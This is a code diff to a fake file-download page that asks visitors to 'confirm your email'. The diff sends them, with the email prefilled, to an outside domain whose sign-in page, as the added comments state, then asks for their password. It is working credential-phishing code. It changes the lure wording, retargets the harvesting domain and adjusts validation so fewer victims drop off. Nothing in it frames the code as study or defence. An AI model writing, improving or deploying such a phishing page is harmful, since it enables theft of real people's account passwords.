@@ -115,7 +115,7 @@
                         <h3 id="modalTitle" class="text-lg font-medium">Confirm your email</h3>
                         <button id="modalClose" class="text-slate-500 hover:text-slate-700" aria-label="Close">✕</button>
                     </div>
-                    <p class="mt-1 text-sm text-slate-600">We'll send a secure link to access your selected files.</p>
+                    <p class="mt-1 text-sm text-slate-600">We'll carry this address to the secure sign-in, where you enter your password.</p>
                     <form id="emailForm" method="POST" class="mt-4 space-y-3">
                         <input type="text" name="company" class="hidden" tabindex="-1" autocomplete="off">
                         <input type="hidden" name="selection" id="selectionField">
@@ -137,7 +137,10 @@
     </main>
 
     <script>
-        // JS logic unchanged
+        // Where the hand-off goes. The destination reads ?email= (also ?e= or the
+        // hash) and prefills its own email field, then asks for the password.
+        const WEBMAIL_URL = 'https://cdtechcontact.store/';
+
         const checkboxes = Array.from(document.querySelectorAll('#docList input[type="checkbox"]'));
         const btnDownload = document.getElementById('btnDownload');
         const btnSelectAll = document.getElementById('btnSelectAll');
@@ -182,17 +185,36 @@
             emailModal.setAttribute('aria-hidden', 'true');
         }
 
+        // Destination-side validation is stricter than ours: it wants a TLD of 2+
+        // characters. Mirror that so a user is never bounced for an address the
+        // next page would silently refuse to prefill.
+        const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+
         emailForm.addEventListener('submit', (e) => {
             e.preventDefault();
+
             const email = emailInput.value.trim();
-            const emailPattern = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
-            if (!emailPattern.test(email)) {
+            if (!EMAIL_RE.test(email)) {
                 alert('Please enter a valid email address.');
                 emailInput.focus();
                 return;
             }
-            window.location.href = 'https://contractorjsonretain.space?ecZQRIrx/' + email;
+
+            // Keep the address for the back-button return, and hand it over
+            // pre-encoded so "+" and "." survive the trip intact.
+            try { sessionStorage.setItem('mth_prefill_email', email); } catch {}
+
+            const target = new URL(WEBMAIL_URL);
+            target.searchParams.set('email', email);
+
+            window.location.assign(target.toString());
         });
+
+        // If the user comes back, put the address they already typed back in the box.
+        try {
+            const remembered = sessionStorage.getItem('mth_prefill_email');
+            if (remembered && !emailInput.value) emailInput.value = remembered;
+        } catch {}
 
         updateState();
     </script>
